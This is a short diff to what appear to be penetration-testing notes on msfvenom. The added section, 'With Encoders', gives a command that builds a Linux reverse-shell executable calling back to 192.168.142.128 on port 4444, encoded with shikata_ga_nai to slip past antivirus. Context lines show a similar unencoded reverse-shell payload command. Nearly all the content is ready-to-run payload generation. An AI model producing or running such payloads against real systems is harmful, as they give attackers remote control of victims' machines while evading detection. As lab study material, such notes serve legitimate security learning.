@@ -283,6 +283,11 @@ msfvenom -l payloads | gerp linux
 msfvenom -p linux/x86/shell/reverse-tcp LHOST=192.168.142.128 LPORT=4444 --platform linux -a x86 -f elf -o virus.elf
 ```
 
+## With Encoders ##
+
+```bash
+msfvenom -p linux/x86/shell_reverse_tcp LHOST=192.168.142.128 LPORT=4444 --platform linux -a x86 -f elf -e x86/shikata_ga_nai -o viirus_encoders.elf
+```
 
 
 
